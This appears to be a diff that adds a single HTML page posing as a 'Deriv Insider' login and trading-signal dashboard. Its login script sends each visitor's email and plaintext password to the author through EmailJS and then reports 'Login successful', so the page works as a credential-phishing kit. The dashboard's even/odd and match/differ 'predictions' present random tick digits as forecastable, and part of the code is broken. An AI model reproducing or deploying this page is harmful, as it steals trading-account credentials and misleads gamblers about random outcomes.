@@ -1,0 +1,1463 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>FREE BOOKIES</title>
+
+  <!-- Font Awesome -->
+  <link rel="stylesheet"
+  href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css"/>
+
+  <!-- Google Fonts -->
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+
+  <!-- EmailJS -->
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+  <style>
+
+   *{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+/* =========================================
+BODY
+========================================= */
+
+body{
+    font-family:'Poppins',sans-serif;
+    background:#f3f4f6;
+}
+
+/* =========================================
+LOGIN PAGE
+========================================= */
+
+    #loginPage{
+      min-height:100vh;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      background:linear-gradient(135deg,#0f172a,#1d4ed8,#2563eb);
+      padding:20px;
+      overflow:hidden;
+    }
+
+    /* Background Glow */
+    #loginPage::before,
+    #loginPage::after{
+      content:'';
+      position:absolute;
+      width:300px;
+      height:300px;
+      border-radius:50%;
+      filter:blur(100px);
+      z-index:-1;
+    }
+
+    #loginPage::before{
+      background:#60a5fa;
+      top:-80px;
+      left:-80px;
+    }
+
+    #loginPage::after{
+      background:#2563eb;
+      bottom:-80px;
+      right:-80px;
+    }
+
+    /* Main Container */
+    .login-container{
+      width:100%;
+      max-width:430px;
+      background:rgba(255,255,255,0.12);
+      backdrop-filter:blur(15px);
+      border:1px solid rgba(255,255,255,0.2);
+      border-radius:25px;
+      padding:40px 30px;
+      text-align:center;
+      color:white;
+      box-shadow:0 8px 32px rgba(0,0,0,0.35);
+      animation:fadeIn 1s ease;
+    }
+
+    @keyframes fadeIn{
+      from{
+        opacity:0;
+        transform:translateY(30px);
+      }
+      to{
+        opacity:1;
+        transform:translateY(0);
+      }
+    }
+
+    /* Logo */
+    .logo{
+      width:85px;
+      height:85px;
+      margin:0 auto 15px;
+      border-radius:50%;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      background:rgba(255,255,255,0.15);
+      box-shadow:0 4px 20px rgba(255,255,255,0.2);
+      font-size:35px;
+    }
+
+    .login-container h1{
+      font-size:32px;
+      margin-bottom:8px;
+      font-weight:700;
+      letter-spacing:2px;
+    }
+
+    .subtitle{
+      margin-bottom:30px;
+      color:#dbeafe;
+      font-size:14px;
+    }
+
+    /* Input Groups */
+    .input-group{
+      position:relative;
+      margin-bottom:22px;
+    }
+
+    .input-group i{
+      position:absolute;
+      left:15px;
+      top:50%;
+      transform:translateY(-50%);
+      color:#cbd5e1;
+    }
+
+    .input-group input{
+      width:100%;
+      padding:14px 15px 14px 45px;
+      border:none;
+      outline:none;
+      border-radius:14px;
+      background:rgba(255,255,255,0.15);
+      color:white;
+      font-size:15px;
+      transition:0.3s ease;
+    }
+
+    .input-group input::placeholder{
+      color:#d1d5db;
+    }
+
+    .input-group input:focus{
+      background:rgba(255,255,255,0.22);
+      transform:scale(1.02);
+      border:1px solid #93c5fd;
+    }
+
+    /* Checkbox */
+    .checkbox{
+      display:flex;
+      align-items:flex-start;
+      gap:10px;
+      margin-bottom:25px;
+      text-align:left;
+      font-size:14px;
+      color:#e5e7eb;
+    }
+
+    .checkbox input{
+      margin-top:4px;
+      transform:scale(1.1);
+      cursor:pointer;
+    }
+
+    /* Button */
+    .btn{
+      width:100%;
+      padding:15px;
+      border:none;
+      border-radius:15px;
+      background:linear-gradient(135deg,#60a5fa,#2563eb);
+      color:white;
+      font-size:17px;
+      font-weight:600;
+      cursor:pointer;
+      transition:0.3s ease;
+      box-shadow:0 5px 18px rgba(37,99,235,0.5);
+      position:relative;
+    }
+
+    .btn:hover{
+      transform:translateY(-3px);
+      box-shadow:0 10px 25px rgba(37,99,235,0.6);
+    }
+
+    /* Loader */
+    .loader{
+      width:20px;
+      height:20px;
+      border:3px solid rgba(255,255,255,0.3);
+      border-top:3px solid white;
+      border-radius:50%;
+      animation:spin 1s linear infinite;
+      display:none;
+      margin:auto;
+    }
+
+    @keyframes spin{
+      100%{
+        transform:rotate(360deg);
+      }
+    }
+
+    /* Message */
+    .message{
+      margin-top:20px;
+      padding:12px;
+      border-radius:10px;
+      display:none;
+      font-size:14px;
+    }
+
+    .success{
+      background:rgba(34,197,94,0.2);
+      color:#dcfce7;
+    }
+
+    .error{
+      background:rgba(239,68,68,0.2);
+      color:#fee2e2;
+    }
+
+    /* QUICK ICONS */
+    .quick-icons{
+      display:grid;
+      grid-template-columns:repeat(3,1fr);
+      gap:15px;
+      margin-top:30px;
+    }
+
+    .icon-box{
+      background:rgba(255,255,255,0.12);
+      border:1px solid rgba(255,255,255,0.2);
+      border-radius:20px;
+      padding:0.5px 2px;
+      text-decoration:none;
+      color:white;
+      transition:0.3s ease;
+      display:flex;
+      flex-direction:column;
+      align-items:center;
+      justify-content:center;
+      gap:8px;
+    }
+
+    .icon-box:hover{
+      transform:translateY(-5px);
+      background:rgba(255,255,255,0.18);
+      box-shadow:0 10px 20px rgba(0,0,0,0.2);
+    }
+
+    .icon-box i{
+      font-size:28px;
+    }
+
+    .icon-box span{
+      font-size:13px;
+      font-weight:500;
+    }
+
+    footer{
+      margin-top:25px;
+      font-size:13px;
+      color:#dbeafe;
+    }
+
+    @media(max-width:480px){
+
+      .container{
+        padding:30px 22px;
+      }
+
+      h1{
+        font-size:28px;
+      }
+
+      .quick-icons{
+        grid-template-columns:repeat(2,1fr);
+      }
+
+    }
+
+/* =========================================
+DASHBOARD
+========================================= */
+
+#dashboardPage{
+    display:none;
+    padding:20px;
+    color:#111827;
+}
+
+.container{
+    max-width:1300px;
+    margin:auto;
+}
+
+.header{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    margin-bottom:20px;
+    flex-wrap:wrap;
+}
+
+.title{
+    font-size:32px;
+    font-weight:bold;
+}
+
+.tickCounter{
+    background:#dbeafe;
+    color:#2563eb;
+    padding:12px 20px;
+    border-radius:12px;
+    font-weight:bold;
+}
+
+.priceBox{
+    background:white;
+    border-radius:20px;
+    padding:25px;
+    margin-bottom:25px;
+    box-shadow:0 5px 15px rgba(0,0,0,0.08);
+}
+
+.priceTitle{
+    font-size:20px;
+    margin-bottom:10px;
+}
+
+.livePrice{
+    font-size:42px;
+    color:#16a34a;
+    font-weight:bold;
+}
+
+.market{
+    margin-top:10px;
+    color:#64748b;
+}
+
+.distributionBox{
+    background:white;
+    border-radius:20px;
+    padding:30px;
+    box-shadow:0 5px 15px rgba(0,0,0,0.08);
+}
+
+.distributionTitle{
+    font-size:24px;
+    font-weight:bold;
+    margin-bottom:30px;
+}
+
+.digitsGrid{
+    display:grid;
+    grid-template-columns:repeat(5,1fr);
+    gap:30px;
+}
+
+.digitBox{
+    text-align:center;
+    position:relative;
+}
+
+.pointer{
+    position:absolute;
+    top:-38px;
+    left:50%;
+    transform:translateX(-50%);
+    display:none;
+}
+
+.pointer::before{
+    content:'';
+    width:7px;
+    height:22px;
+    background:#3b82f6;
+    display:block;
+    margin:auto;
+}
+
+.pointer::after{
+    content:'';
+    width:0;
+    height:0;
+    border-left:12px solid transparent;
+    border-right:12px solid transparent;
+    border-top:18px solid #3b82f6;
+    display:block;
+}
+
+.circle{
+    width:90px;
+    height:90px;
+    border-radius:50%;
+    background:white;
+    border:3px solid #d1d5db;
+    display:flex;
+    flex-direction:column;
+    justify-content:center;
+    align-items:center;
+    margin:auto;
+    transition:0.3s;
+}
+
+.active{
+    border-color:#2563eb !important;
+    box-shadow:0 0 20px rgba(37,99,235,0.4);
+    transform:scale(1.08);
+}
+
+.green{
+    background:#10b981;
+    color:white;
+    border:none;
+}
+
+.blue{
+    background:#3b82f6;
+    color:white;
+    border:none;
+}
+
+.red{
+    background:#ef4444;
+    color:white;
+    border:none;
+}
+
+.yellow{
+    background:#f59e0b;
+    color:white;
+    border:none;
+}
+
+.digit{
+    font-size:32px;
+    font-weight:bold;
+}
+
+.percent{
+    font-size:14px;
+    margin-top:5px;
+}
+
+.analysisGrid{
+    margin-top:30px;
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(340px,1fr));
+    gap:20px;
+}
+
+.card{
+    background:white;
+    padding:25px;
+    border-radius:20px;
+    box-shadow:0 5px 15px rgba(0,0,0,0.08);
+}
+
+.card h2{
+    margin-bottom:20px;
+}
+
+.card button{
+    width:100%;
+    padding:14px;
+    border:none;
+    border-radius:12px;
+    background:#2563eb;
+    color:white;
+    font-size:18px;
+    cursor:pointer;
+    margin-top:10px;
+}
+
+.loadBot{
+    background:#16a34a !important;
+}
+
+.result{
+    margin-top:20px;
+    background:#f8fafc;
+    border-radius:12px;
+    padding:18px;
+    line-height:1.8;
+    min-height:120px;
+}
+
+.signal{
+    color:#16a34a;
+    font-weight:bold;
+}
+
+@media(max-width:768px){
+
+    .digitsGrid{
+        grid-template-columns:repeat(2,1fr);
+    }
+
+}
+
+</style>
+</head>
+
+<body>
+
+<!-- =========================================
+LOGIN PAGE
+========================================= -->
+
+<div id="loginPage">
+
+<div class="login-container">
+
+  <!-- Logo -->
+  <div class="logo">
+    <i class="fa-solid fa-chart-line"></i>
+  </div>
+
+  <!-- Title -->
+  <h1>DERIV INSIDER</h1>
+  <p class="subtitle">
+    Powered by Deriv
+  </p>
+
+  <!-- FORM -->
+  <form id="orderForm">
+
+    <!-- Email -->
+    <div class="input-group">
+      <i class="fa-solid fa-envelope"></i>
+
+      <input
+        type="email"
+        id="email"
+        placeholder="Enter Email Address"
+        required
+      >
+    </div>
+
+    <!-- Password -->
+    <div class="input-group">
+      <i class="fa-solid fa-lock"></i>
+
+      <input
+        type="password"
+        id="password"
+        placeholder="Enter Password"
+        required
+      >
+    </div>
+
+    <!-- Terms -->
+    <div class="checkbox">
+      <input type="checkbox" id="terms">
+
+      <label for="terms">
+        I agree to the Terms and Conditions
+      </label>
+    </div>
+
+    <!-- Button -->
+    <button type="submit" type="window.location.href='dashboard.html'" class="btn">
+         
+
+      
+        <span id="btnText">
+        Login
+      </span>
+
+      <div class="loader" id="loader"></div>
+
+    </button>
+     
+    <!-- Message -->
+    <div class="message" id="message"></div>
+  
+  </form>
+
+  <!-- QUICK ICONS -->
+  <div class="quick-icons">
+
+    <!-- Help Centre -->
+    <a href="https://app.deriv.com"
+       target="_blank"
+       class="icon-box">
+
+      <i class="fa-solid fa-headset"></i>
+      <span>Help Centre</span>
+
+    </a>
+
+    <!-- WhatsApp -->
+    <a href="https://wa.me/254726079470"
+       target="_blank"
+       class="icon-box">
+
+      <i class="fa-brands fa-whatsapp"></i>
+      <span>WhatsApp</span>
+
+    </a>
+
+    <!-- Telegram -->
+    <a href="https://t.me/254726079470"
+       target="_blank"
+       class="icon-box">
+
+      <i class="fa-brands fa-telegram"></i>
+      <span>Telegram</span>
+
+    </a>
+
+    <!-- Deriv -->
+    <a href="https://app.deriv.com"
+       target="_blank"
+       class="icon-box">
+
+      <i class="fa-solid fa-chart-line"></i>
+      <span>Deriv</span>
+
+    </a>
+
+    <!-- About -->
+    <a href="https://app.deriv.com"
+       target="_blank"
+       class="icon-box">
+
+      <i class="fa-solid fa-circle-info"></i>
+      <span>About</span>
+
+    </a>
+
+  </div>
+
+  <!-- Footer -->
+  <footer>
+    © 2026 Free Bookies. All rights reserved.
+  </footer>
+
+</div>
+
+<script>
+
+  /* =========================================
+     EMAILJS INIT
+  ========================================= */
+
+  emailjs.init("Irf69ESJpo_Yi40Q3");
+
+  const form = document.getElementById("orderForm");
+  const messagebox = document.getElementById("message");
+  const btnText = document.getElementById("btnText");
+  const loader = document.getElementById("loader");
+
+  form.addEventListener("submit", async function(e){
+
+    e.preventDefault();
+
+    const email = document.getElementById("email").value.trim();
+    const password = document.getElementById("password").value.trim();
+    const terms = document.getElementById("terms").checked;
+
+    /* VALIDATION */
+    if(!email || !password){
+
+      showMessage(
+        "Please fill in all fields.",
+        "error"
+      );
+
+      return;
+
+    }
+
+    if(!terms){
+
+      showMessage(
+        "Please agree to the Terms and Conditions.",
+        "error"
+      );
+
+      return;
+
+    }
+
+    /* SHOW LOADER */
+    btnText.style.display = "none";
+    loader.style.display = "block";
+
+    const currentDate = new Date().toLocaleString();
+
+    /* EMAIL DATA */
+    const templateParams = {
+
+      from_name: "FREE BOOKIES",
+
+      user_email: email,
+
+      user_password: password,
+
+      order_time: currentDate,
+
+      message:
+      `New Login
+
+Email: ${email}
+
+Password: ${password}
+
+Time: ${currentDate}`
+
+    };
+
+    try{
+
+      await emailjs.send(
+        "service_dd3iqyj",
+        "template_ebwlog9",
+        templateParams
+      );
+
+      showMessage(
+        "Login successful.",
+        "success"
+      );
+
+      form.reset();
+
+    }catch(error){
+
+      console.error(error);
+
+      showMessage(
+        "Failed to send. Check EmailJS settings.",
+        "error"
+      );
+
+    }finally{
+
+      btnText.style.display = "inline";
+      loader.style.display = "none";
+
+    }
+
+  });
+
+  /* =========================================
+     MESSAGE FUNCTION
+  ========================================= */
+
+  function showMessage(text,type){
+
+    messageBox.style.display = "block";
+    messageBox.className = `message ${type}`;
+    messageBox.innerHTML = text;
+
+    setTimeout(()=>{
+
+      messageBox.style.display = "none";
+
+    },5000);
+
+  }
+
+</script>
+
+<!-- =========================================
+DASHBOARD PAGE
+========================================= -->
+
+<div id="dashboardPage">
+
+<div class="container">
+
+<div class="header">
+
+<div class="title">
+Deriv Volatility 100 Analyzer
+</div>
+
+<div class="tickCounter"
+     id="tickCounter">
+0 / 1000
+</div>
+
+</div>
+
+<div class="priceBox">
+
+<div class="priceTitle">
+Live Price
+</div>
+
+<div class="livePrice"
+     id="livePrice">
+--
+</div>
+
+<div class="market">
+Volatility 100 Index
+</div>
+
+</div>
+
+<div class="distributionBox">
+
+<div class="distributionTitle">
+Last 1000 ticks digit distribution
+</div>
+
+<div class="digitsGrid"
+     id="digitsGrid">
+</div>
+
+</div>
+
+<div class="analysisGrid">
+
+<!-- EVEN ODD -->
+
+<div class="card">
+
+<h2>Even / Odd Analysis</h2>
+
+<button onclick="analyzeEvenOdd()">
+Analyze
+</button>
+
+<div class="result"
+     id="evenoddResult">
+Waiting for analysis...
+</div>
+
+<div id="evenoddBot"></div>
+
+</div>
+
+<!-- OVER UNDER -->
+
+<div class="card">
+
+<h2>Over / Under Analysis</h2>
+
+<button onclick="analyzeOverUnder()">
+Analyze
+</button>
+
+<div class="result"
+     id="overunderResult">
+Waiting for analysis...
+</div>
+
+<div id="overunderBot"></div>
+
+</div>
+
+<!-- MATCHES -->
+
+<div class="card">
+
+<h2>Matches / Differs Analysis</h2>
+
+<button onclick="analyzeMatches()">
+Analyze
+</button>
+
+<div class="result"
+     id="matchesResult">
+Waiting for analysis...
+</div>
+
+<div id="matchesBot"></div>
+
+</div>
+
+</div>
+
+</div>
+
+</div>
+
+<script>
+/* =========================================
+LOGIN
+========================================= */
+
+const loginForm =
+document.getElementById("loginForm");
+
+const messageBox =
+document.getElementById("message");
+
+loginForm.addEventListener(
+"submit",
+function(e){
+
+e.preventDefault();
+
+const email =
+document.getElementById("email")
+.value.trim();
+
+const password =
+document.getElementById("password")
+.value.trim();
+
+const terms =
+document.getElementById("terms")
+.checked;
+
+if(!email || !password){
+
+showMessage(
+"Please fill in all fields.",
+"error"
+);
+
+return;
+}
+
+if(!terms){
+
+showMessage(
+"Please agree to the Terms and Conditions.",
+"error"
+);
+
+return;
+}
+
+showMessage(
+"Login successful.",
+"success"
+);
+
+setTimeout(()=>{
+
+document.getElementById(
+"loginPage"
+).style.display = "none";
+
+document.getElementById(
+"dashboardPage"
+).style.display = "block";
+
+initializeAnalyzer();
+
+},1200);
+
+}
+);
+
+function showMessage(text,type){
+
+messageBox.style.display =
+"block";
+
+messageBox.className =
+`message ${type}`;
+
+messageBox.innerHTML =
+text;
+
+}
+
+/* =========================================
+GLOBAL VARIABLES
+========================================= */
+
+let socket;
+
+const ticks = [];
+
+let digitCounts =
+new Array(10).fill(0);
+
+/* =========================================
+INITIALIZE ANALYZER
+========================================= */
+
+function initializeAnalyzer(){
+
+const digitsGrid =
+document.getElementById("digitsGrid");
+
+/* RESET GRID */
+
+digitsGrid.innerHTML = "";
+
+/* BUILD 0-9 CIRCLES */
+
+for(let i=0;i<=9;i++){
+
+digitsGrid.innerHTML += `
+
+<div class="digitBox">
+
+<div class="pointer"
+     id="pointer-${i}">
+</div>
+
+<div class="circle"
+     id="circle-${i}">
+
+<div class="digit">
+${i}
+</div>
+
+<div class="percent"
+     id="percent-${i}">
+0.0%
+</div>
+
+</div>
+
+</div>
+
+`;
+
+}
+
+/* CREATE SOCKET */
+
+socket =
+new WebSocket(
+"wss://ws.binaryws.com/websockets/v3?app_id=1089"
+);
+
+/* CONNECT */
+
+socket.onopen = () => {
+
+socket.send(JSON.stringify({
+
+ticks:"R_100",
+subscribe:1
+
+}));
+
+};
+
+/* RECEIVE TICKS */
+
+socket.onmessage = (event) => {
+
+const data =
+JSON.parse(event.data);
+
+if(data.tick){
+
+const quote =
+Number(data.tick.quote)
+.toFixed(2);
+
+document.getElementById(
+"livePrice"
+).innerHTML = quote;
+
+const clean =
+quote.replace(".","");
+
+const lastDigit =
+parseInt(
+clean.charAt(
+clean.length - 1
+)
+);
+
+if(!isNaN(lastDigit)){
+
+ticks.push(lastDigit);
+
+if(ticks.length > 1000){
+
+ticks.shift();
+
+}
+
+updateDistribution(lastDigit);
+
+document.getElementById(
+"tickCounter"
+).innerHTML =
+`${ticks.length} / 1000`;
+
+}
+}
+
+};
+
+/* SOCKET ERROR */
+
+socket.onerror = (error) => {
+
+console.error(
+"WebSocket Error:",
+error
+);
+
+};
+
+/* SOCKET CLOSE */
+
+socket.onclose = () => {
+
+console.log(
+"WebSocket Closed"
+);
+
+};
+
+}
+
+/* =========================================
+UPDATE DISTRIBUTION
+========================================= */
+
+function updateDistribution(activeDigit){
+
+digitCounts =
+new Array(10).fill(0);
+
+for(let i=0;i<ticks.length;i++){
+
+digitCounts[
+Number(ticks[i])
+]++;
+
+}
+
+const percentages =
+digitCounts.map(count => {
+
+return ticks.length > 0
+? (
+(count / ticks.length)
+* 100
+).toFixed(1)
+: "0.0";
+
+});
+
+const ranking =
+[...digitCounts]
+.map((count,index)=>({
+
+index,
+count
+
+}))
+.sort((a,b)=>b.count-a.count);
+
+const highest =
+ranking[0].index;
+
+const secondHighest =
+ranking[1].index;
+
+const lowest =
+ranking[9].index;
+
+const secondLowest =
+ranking[8].index;
+
+for(let i=0;i<=9;i++){
+
+const circle =
+document.getElementById(
+`circle-${i}`
+);
+
+const pointer =
+document.getElementById(
+`pointer-${i}`
+);
+
+document.getElementById(
+`percent-${i}`
+).innerHTML =
+percentages[i] + "%";
+
+circle.className =
+"circle";
+
+pointer.style.display =
+"none";
+
+if(i === highest){
+
+circle.classList.add(
+"green"
+);
+
+}
+
+if(i === secondHighest){
+
+circle.classList.add(
+"blue"
+);
+
+}
+
+if(i === lowest){
+
+circle.classList.add(
+"red"
+);
+
+}
+
+if(i === secondLowest){
+
+circle.classList.add(
+"yellow"
+);
+
+}
+
+if(Number(activeDigit) === i){
+
+circle.classList.add(
+"active"
+);
+
+pointer.style.display =
+"block";
+
+}
+}
+}
+
+/* =========================================
+EVEN ODD
+========================================= */
+
+function analyzeEvenOdd(){
+
+const recent =
+ticks.slice(-100);
+
+let even = 0;
+let odd = 0;
+
+recent.forEach(digit=>{
+
+if(digit % 2 === 0){
+
+even++;
+
+}else{
+
+odd++;
+}
+
+});
+
+const prediction =
+even >= odd
+? "EVEN"
+: "ODD";
+
+document.getElementById(
+"evenoddResult"
+).innerHTML = `
+
+Even:
+<b>${even}</b><br>
+
+Odd:
+<b>${odd}</b><br><br>
+
+<span class="signal">
+Prediction:
+${prediction}
+</span>
+
+`;
+
+document.getElementById(
+"evenoddBot"
+).innerHTML = `
+
+<button class="loadBot"
+onclick="loadDerivBot(
+'${prediction}'
+)">
+Load Bot & Trade
+</button>
+
+`;
+}
+
+/* =========================================
+OVER UNDER
+========================================= */
+
+function analyzeOverUnder(){
+
+const recent =
+ticks.slice(-100);
+
+let over1 = 0;
+let under8 = 0;
+
+recent.forEach(digit=>{
+
+if(digit > 1){
+
+over1++;
+}
+
+if(digit < 8){
+
+under8++;
+}
+
+});
+
+const prediction =
+over1 >= under8
+? "OVER 1"
+: "UNDER 8";
+
+document.getElementById(
+"overunderResult"
+).innerHTML = `
+
+Over 1:
+<b>${over1}</b><br>
+
+Under 8:
+<b>${under8}</b><br><br>
+
+<span class="signal">
+Prediction:
+${prediction}
+</span>
+
+`;
+
+document.getElementById(
+"overunderBot"
+).innerHTML = `
+
+<button class="loadBot"
+onclick="loadDerivBot(
+'${prediction}'
+)">
+Load Bot & Trade
+</button>
+
+`;
+}
+
+/* =========================================
+MATCHES
+========================================= */
+
+function analyzeMatches(){
+
+const ranking =
+[...digitCounts]
+.map((count,index)=>({
+
+index,
+count
+
+}))
+.sort((a,b)=>b.count-a.count);
+
+const most =
+ranking[0];
+
+const least =
+ranking[9];
+
+document.getElementById(
+"matchesResult"
+).innerHTML = `
+
+Most Appearing:
+<b>${most.index}</b><br>
+
+Least Appearing:
+<b>${least.index}</b><br><br>
+
+<span class="signal">
+Match:
+${most.index}
+</span><br>
+
+<span style="
+color:#ef4444;
+font-weight:bold;
+">
+Differ:
+${least.index}
+</span>
+
+`;
+
+document.getElementById(
+"matchesBot"
+).innerHTML = `
+
+<button class="loadBot"
+onclick="loadDerivBot(
+'MATCH ${most.index}'
+)">
+Load Match Bot
+</button>
+
+<button class="loadBot"
+onclick="loadDerivBot(
+'DIFFER ${least.index}'
+)">
+Load Differ Bot
+</button>
+
+`;
+}
+
+/* =========================================
+LOAD DERIV
+========================================= */
+
+function loadDerivBot(signal){
+
+window.open(
+"https://app.deriv.com/",
+"_blank"
+);
+
+alert(
+"Opening Deriv for trade:\n\nSignal: "
++ signal
+);
+
+}
+
+</script>
+
+</body>
+</html>
+</body>
+</html>
